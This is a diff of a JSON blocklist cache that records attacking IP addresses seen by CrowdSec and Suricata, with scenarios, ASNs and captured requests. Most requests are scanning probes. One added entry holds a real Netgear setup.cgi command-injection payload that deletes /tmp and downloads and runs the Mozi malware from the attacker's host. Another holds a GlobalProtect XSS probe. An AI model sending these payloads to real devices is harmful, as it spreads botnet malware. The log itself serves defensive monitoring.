@@ -1,311 +1,8 @@
 {
   "schema_version": "2",
   "ttl_days": 7,
-  "updated_at": "2026-12-25T13:00:09.042109Z",
+  "updated_at": "2026-12-26T01:00:12.395701Z",
   "items": {
-    "167.99.64.114": {
-      "ip": "167.99.64.114",
-      "family": "v4",
-      "first_seen": "2026-12-18T23:22:01Z",
-      "last_seen": "2026-12-18T23:22:07Z",
-      "scenarios": {
-        "crowdsec/http-probing": {
-          "count": 1,
-          "last_seen": "2026-12-18T23:22:07Z"
-        },
-        "crowdsec/http-admin-interface-probing": {
-          "count": 1,
-          "last_seen": "2026-12-18T23:22:03Z"
-        },
-        "crowdsec/http-wordpress-scan": {
-          "count": 1,
-          "last_seen": "2026-12-18T23:22:01Z"
-        }
-      },
-      "sources": {
-        "crowdsec": {
-          "count": 3,
-          "first_seen": "2026-12-18T23:22:01Z",
-          "last_seen": "2026-12-18T23:22:07Z",
-          "payloads": [
-            "GET /moddofuns.php",
-            "GET /wp-content/filefuns.php",
-            "GET /wp-admin/filefuns.php",
-            "GET /wp-content/moddofuns.php",
-            "GET /wp-admin/moddofuns.php",
-            "GET /images/images/cache.php",
-            "GET /wp-admin/includes/includes/cache.php",
-            "GET /wp-admin/user/user/cache.php",
-            "GET /cleanup.php",
-            "GET /cache_flush.php",
-            "GET /healthcheck.php"
-          ]
-        }
-      },
-      "asn": "14061",
-      "asn_prefix": "167.99.64.0/20"
-    },
-    "66.132.172.140": {
-      "ip": "66.132.172.140",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:46:05Z",
-      "last_seen": "2026-12-18T13:46:27Z",
-      "scenarios": {
-        "crowdsec/http-technology-probing": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:46:27Z"
-        },
-        "crowdsec/http-bad-user-agent": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:46:05Z"
-        }
-      },
-      "sources": {
-        "crowdsec": {
-          "count": 2,
-          "first_seen": "2026-12-18T13:46:05Z",
-          "last_seen": "2026-12-18T13:46:27Z",
-          "payloads": [
-            "GET /info.php",
-            "GET /",
-            "GET /debug/pprof/"
-          ]
-        }
-      },
-      "asn": "398324",
-      "asn_prefix": "66.132.172.0/24"
-    },
-    "81.10.31.20": {
-      "ip": "81.10.31.20",
-      "family": "v4",
-      "first_seen": "2026-12-18T19:07:57Z",
-      "last_seen": "2026-12-18T19:07:57Z",
-      "scenarios": {
-        "suricata/ET EXPLOIT HackingTrio UA (Hello, World)": {
-          "count": 1,
-          "last_seen": "2026-12-18T19:07:57Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T19:07:57Z",
-          "last_seen": "2026-12-18T19:07:57Z",
-          "sids": [
-            2025576
-          ],
-          "max_priority": 1,
-          "payloads": [
-            "POST /GponForm/diag_Form?images/"
-          ]
-        }
-      },
-      "asn": "8452",
-      "asn_prefix": "81.10.31.0/24"
-    },
-    "143.244.166.94": {
-      "ip": "143.244.166.94",
-      "family": "v4",
-      "first_seen": "2026-12-18T17:22:08Z",
-      "last_seen": "2026-12-18T17:22:08Z",
-      "scenarios": {
-        "suricata/SURICATA TLS invalid SNI length": {
-          "count": 1,
-          "last_seen": "2026-12-18T17:22:08Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T17:22:08Z",
-          "last_seen": "2026-12-18T17:22:08Z",
-          "sids": [
-            2230018
-          ],
-          "max_priority": 3
-        }
-      },
-      "asn": "14061",
-      "asn_prefix": "143.244.160.0/20"
-    },
-    "199.232.82.172": {
-      "ip": "199.232.82.172",
-      "family": "v4",
-      "first_seen": "2026-12-18T17:18:37Z",
-      "last_seen": "2026-12-18T17:18:37Z",
-      "scenarios": {
-        "suricata/SURICATA HTTP unable to match response to request": {
-          "count": 1,
-          "last_seen": "2026-12-18T17:18:37Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T17:18:37Z",
-          "last_seen": "2026-12-18T17:18:37Z",
-          "sids": [
-            2221010
-          ],
-          "max_priority": 3
-        }
-      },
-      "asn": "54113",
-      "asn_prefix": "199.232.80.0/22"
-    },
-    "147.90.234.214": {
-      "ip": "147.90.234.214",
-      "family": "v4",
-      "first_seen": "2026-12-18T16:42:46Z",
-      "last_seen": "2026-12-18T16:42:46Z",
-      "scenarios": {
-        "suricata/ET TOR Known Tor Exit Node Traffic group 18": {
-          "count": 1,
-          "last_seen": "2026-12-18T16:42:46Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T16:42:46Z",
-          "last_seen": "2026-12-18T16:42:46Z",
-          "sids": [
-            2520017
-          ],
-          "max_priority": 2
-        }
-      },
-      "asn": "27284",
-      "asn_prefix": "147.90.234.0/23"
-    },
-    "185.220.101.191": {
-      "ip": "185.220.101.191",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:56:20Z",
-      "last_seen": "2026-12-18T13:56:20Z",
-      "scenarios": {
-        "suricata/ET TOR Known Tor Exit Node Traffic group 48": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:56:20Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T13:56:20Z",
-          "last_seen": "2026-12-18T13:56:20Z",
-          "sids": [
-            2520047
-          ],
-          "max_priority": 2
-        }
-      },
-      "asn": "60729",
-      "asn_prefix": "185.220.101.0/24"
-    },
-    "185.246.188.74": {
-      "ip": "185.246.188.74",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:56:11Z",
-      "last_seen": "2026-12-18T13:56:11Z",
-      "scenarios": {
-        "suricata/ET TOR Known Tor Exit Node Traffic group 56": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:56:11Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T13:56:11Z",
-          "last_seen": "2026-12-18T13:56:11Z",
-          "sids": [
-            2520055
-          ],
-          "max_priority": 2
-        }
-      },
-      "asn": "200651",
-      "asn_prefix": "185.246.188.0/24"
-    },
-    "185.220.101.159": {
-      "ip": "185.220.101.159",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:56:11Z",
-      "last_seen": "2026-12-18T13:56:11Z",
-      "scenarios": {
-        "suricata/ET TOR Known Tor Exit Node Traffic group 45": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:56:11Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T13:56:11Z",
-          "last_seen": "2026-12-18T13:56:11Z",
-          "sids": [
-            2520044
-          ],
-          "max_priority": 2
-        }
-      },
-      "asn": "60729",
-      "asn_prefix": "185.220.101.0/24"
-    },
-    "185.220.101.11": {
-      "ip": "185.220.101.11",
-      "family": "v4",
-      "first_seen": "2026-12-18T13:56:02Z",
-      "last_seen": "2026-12-18T13:56:02Z",
-      "scenarios": {
-        "suricata/ET TOR Known Tor Exit Node Traffic group 41": {
-          "count": 1,
-          "last_seen": "2026-12-18T13:56:02Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T13:56:02Z",
-          "last_seen": "2026-12-18T13:56:02Z",
-          "sids": [
-            2520040
-          ],
-          "max_priority": 2
-        }
-      },
-      "asn": "60729",
-      "asn_prefix": "185.220.101.0/24"
-    },
-    "20.12.242.182": {
-      "ip": "20.12.242.182",
-      "family": "v4",
-      "first_seen": "2026-12-18T22:38:56Z",
-      "last_seen": "2026-12-18T22:38:56Z",
-      "scenarios": {
-        "suricata/ET SCAN Zmap User-Agent (Inbound)": {
-          "count": 1,
-          "last_seen": "2026-12-18T22:38:56Z"
-        }
-      },
-      "sources": {
-        "suricata": {
-          "count": 1,
-          "first_seen": "2026-12-18T22:38:56Z",
-          "last_seen": "2026-12-18T22:38:56Z",
-          "sids": [
-            2029054
-          ],
-          "max_priority": 3,
-          "payloads": [
-            "GET /"
-          ]
-        }
-      },
-      "asn": "8075",
-      "asn_prefix": "20.0.0.0/11"
-    },
     "146.190.27.213": {
       "ip": "146.190.27.213",
       "family": "v4",
@@ -5677,6 +5374,275 @@
       },
       "asn": "5607",
       "asn_prefix": "51.182.64.0/18"
+    },
+    "159.203.113.79": {
+      "ip": "159.203.113.79",
+      "family": "v4",
+      "first_seen": "2026-12-26T00:16:06Z",
+      "last_seen": "2026-12-26T00:16:06Z",
+      "scenarios": {
+        "crowdsec/http-dos-swithcing-ua": {
+          "count": 1,
+          "last_seen": "2026-12-26T00:16:06Z"
+        },
+        "crowdsec/http-probing": {
+          "count": 1,
+          "last_seen": "2026-12-26T00:16:06Z"
+        }
+      },
+      "sources": {
+        "crowdsec": {
+          "count": 2,
+          "first_seen": "2026-12-26T00:16:06Z",
+          "last_seen": "2026-12-26T00:16:06Z",
+          "payloads": [
+            "HEAD /site1/",
+            "HEAD /blog/",
+            "HEAD /portal/",
+            "HEAD /media/",
+            "HEAD /v2/",
+            "HEAD /wordpress/",
+            "HEAD /cms/",
+            "HEAD /news/",
+            "HEAD /",
+            "HEAD /site/",
+            "HEAD /us/",
+            "HEAD /store/"
+          ]
+        }
+      },
+      "asn": "14061",
+      "asn_prefix": "159.203.112.0/20"
+    },
+    "20.14.88.130": {
+      "ip": "20.14.88.130",
+      "family": "v4",
+      "first_seen": "2026-12-25T19:59:26Z",
+      "last_seen": "2026-12-25T19:59:26Z",
+      "scenarios": {
+        "crowdsec/http-technology-probing": {
+          "count": 1,
+          "last_seen": "2026-12-25T19:59:26Z"
+        }
+      },
+      "sources": {
+        "crowdsec": {
+          "count": 1,
+          "first_seen": "2026-12-25T19:59:26Z",
+          "last_seen": "2026-12-25T19:59:26Z",
+          "payloads": [
+            "GET /owa/auth/logon.aspx"
+          ]
+        }
+      },
+      "asn": "8075",
+      "asn_prefix": "20.0.0.0/11"
+    },
+    "203.101.186.151": {
+      "ip": "203.101.186.151",
+      "family": "v4",
+      "first_seen": "2026-12-25T19:53:42Z",
+      "last_seen": "2026-12-25T19:53:43Z",
+      "scenarios": {
+        "crowdsec/http-cve-probing": {
+          "count": 1,
+          "last_seen": "2026-12-25T19:53:43Z"
+        },
+        "crowdsec/netgear_rce": {
+          "count": 1,
+          "last_seen": "2026-12-25T19:53:43Z"
+        },
+        "suricata/SERVER-WEBAPP Netgear DGN1000 series routers authentication bypass attempt": {
+          "count": 1,
+          "last_seen": "2026-12-25T19:53:42Z"
+        }
+      },
+      "sources": {
+        "crowdsec": {
+          "count": 2,
+          "first_seen": "2026-12-25T19:53:43Z",
+          "last_seen": "2026-12-25T19:53:43Z",
+          "payloads": [
+            "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*&wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear&sh+netgear&curpath=/&currentsetting.htm=1"
+          ]
+        },
+        "suricata": {
+          "count": 1,
+          "first_seen": "2026-12-25T19:53:42Z",
+          "last_seen": "2026-12-25T19:53:42Z",
+          "sids": [
+            44687
+          ],
+          "max_priority": 1,
+          "payloads": [
+            "GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://203.101.186.151:35868/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1"
+          ]
+        }
+      },
+      "asn": "9541",
+      "asn_prefix": "203.101.186.0/24"
+    },
+    "82.230.204.228": {
+      "ip": "82.230.204.228",
+      "family": "v4",
+      "first_seen": "2026-12-25T18:29:53Z",
+      "last_seen": "2026-12-25T18:46:12Z",
+      "scenarios": {
+        "crowdsec/Enabling body inspection": {
+          "count": 5,
+          "last_seen": "2026-12-25T18:46:12Z"
+        }
+      },
+      "sources": {
+        "crowdsec": {
+          "count": 5,
+          "first_seen": "2026-12-25T18:29:53Z",
+          "last_seen": "2026-12-25T18:46:12Z"
+        }
+      },
+      "asn": "12322",
+      "asn_prefix": "82.230.192.0/19"
+    },
+    "217.69.10.232": {
+      "ip": "217.69.10.232",
+      "family": "v4",
+      "first_seen": "2026-12-25T16:57:04Z",
+      "last_seen": "2026-12-25T17:48:43Z",
+      "scenarios": {
+        "crowdsec/http-technology-probing": {
+          "count": 3,
+          "last_seen": "2026-12-25T17:48:43Z"
+        },
+        "crowdsec/http-cve-probing": {
+          "count": 2,
+          "last_seen": "2026-12-25T17:23:58Z"
+        },
+        "crowdsec/CVE-2024-0012": {
+          "count": 1,
+          "last_seen": "2026-12-25T16:57:04Z"
+        }
+      },
+      "sources": {
+        "crowdsec": {
+          "count": 6,
+          "first_seen": "2026-12-25T16:57:04Z",
+          "last_seen": "2026-12-25T17:48:43Z",
+          "payloads": [
+            "GET /global-protect/portal/images/3NyON2lLzmYETYaa4646HPFprzZ.txt",
+            "GET /global-protect/login.esp",
+            "GET /php/ztp_gate.php/.js.map",
+            "GET /global-protect/login.esp?user=j%22&-alert(1)-%22x"
+          ]
+        }
+      },
+      "asn": "20473",
+      "asn_prefix": "217.69.0.0/20"
+    },
+    "20.38.35.18": {
+      "ip": "20.38.35.18",
+      "family": "v4",
+      "first_seen": "2026-12-25T16:48:55Z",
+      "last_seen": "2026-12-25T16:48:55Z",
+      "scenarios": {
+        "suricata/SURICATA HTTP unable to match response to request": {
+          "count": 1,
+          "last_seen": "2026-12-25T16:48:55Z"
+        }
+      },
+      "sources": {
+        "suricata": {
+          "count": 1,
+          "first_seen": "2026-12-25T16:48:55Z",
+          "last_seen": "2026-12-25T16:48:55Z",
+          "sids": [
+            2221010
+          ],
+          "max_priority": 3
+        }
+      },
+      "asn": "8075",
+      "asn_prefix": "20.36.0.0/14"
+    },
+    "2a06:4880:c000:0000:0000:0000:0000:00f6": {
+      "ip": "2a06:4880:c000:0000:0000:0000:0000:00f6",
+      "family": "v6",
+      "first_seen": "2026-12-25T16:36:46Z",
+      "last_seen": "2026-12-25T16:36:46Z",
+      "scenarios": {
+        "suricata/SURICATA IKE invalid proposal": {
+          "count": 1,
+          "last_seen": "2026-12-25T16:36:46Z"
+        }
+      },
+      "sources": {
+        "suricata": {
+          "count": 1,
+          "first_seen": "2026-12-25T16:36:46Z",
+          "last_seen": "2026-12-25T16:36:46Z",
+          "sids": [
+            2224009
+          ],
+          "max_priority": 3
+        }
+      },
+      "asn": "211298",
+      "asn_prefix": "2a06:4880::/32"
+    },
+    "144.6.73.153": {
+      "ip": "144.6.73.153",
+      "family": "v4",
+      "first_seen": "2026-12-25T14:31:17Z",
+      "last_seen": "2026-12-25T14:31:17Z",
+      "scenarios": {
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost": {
+          "count": 1,
+          "last_seen": "2026-12-25T14:31:17Z"
+        }
+      },
+      "sources": {
+        "suricata": {
+          "count": 1,
+          "first_seen": "2026-12-25T14:31:17Z",
+          "last_seen": "2026-12-25T14:31:17Z",
+          "sids": [
+            2072593
+          ],
+          "max_priority": 3,
+          "payloads": [
+            "GET /identity"
+          ]
+        }
+      },
+      "asn": "4764",
+      "asn_prefix": "144.6.72.0/22"
+    },
+    "4.148.17.55": {
+      "ip": "4.148.17.55",
+      "family": "v4",
+      "first_seen": "2026-12-25T14:20:50Z",
+      "last_seen": "2026-12-25T14:20:50Z",
+      "scenarios": {
+        "suricata/ET SCAN Zmap User-Agent (Inbound)": {
+          "count": 1,
+          "last_seen": "2026-12-25T14:20:50Z"
+        }
+      },
+      "sources": {
+        "suricata": {
+          "count": 1,
+          "first_seen": "2026-12-25T14:20:50Z",
+          "last_seen": "2026-12-25T14:20:50Z",
+          "sids": [
+            2029054
+          ],
+          "max_priority": 3,
+          "payloads": [
+            "GET /hudson"
+          ]
+        }
+      },
+      "asn": "8075",
+      "asn_prefix": "4.144.0.0/12"
     }
   },
   "asn_names": {
@@ -5693,14 +5659,9 @@
     "135377": "UCLOUD-HK-AS-AP - UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED",
     "211619": "MAXKO MAXKO d.o.o.",
     "9808": "CHINAMOBILE-CN - China Mobile Communications Group Co., Ltd.",
-    "200651": "FlokiNET FlokiNET ehf",
-    "27284": "FOURPLEX-ASN - Fourplex Telecom LLC",
-    "54113": "FASTLY - Fastly, Inc.",
     "1257": "SWIPNET - Tele2 Sverige AB",
     "18822": "AS18822 - Manquehuenet",
     "32934": "FACEBOOK - Meta Platforms, Inc.",
-    "60729": "TORSERVERS-NET Stiftung Erneuerbare Freiheit",
-    "8452": "TE-AS - IDDQD-AS",
     "136180": "IPIP-CN - Beijing Tiantexin Tech. Co., Ltd.",
     "270814": "AS270814 - ZAAZ PROVEDOR DE INTERNET E TELECOMUNICACOES LTDA",
     "16735": "AS16735 - ALGAR TELECOM S/A",
@@ -5751,6 +5712,9 @@
     "23470": "RELIABLESITE - ReliableSite.Net LLC",
     "218785": "TC-DATACENTER TC DATACENTER LIMITED",
     "43515": "YOUTUBE Google Ireland Limited",
-    "5607": "BSKYB-BROADBAND-AS Sky UK Limited"
+    "5607": "BSKYB-BROADBAND-AS Sky UK Limited",
+    "12322": "PROXAD Free SAS",
+    "20473": "AS-VULTR - The Constant Company, LLC",
+    "4764": "WIDEBAND-AS-AP - Aussie Broadband"
   }
 }
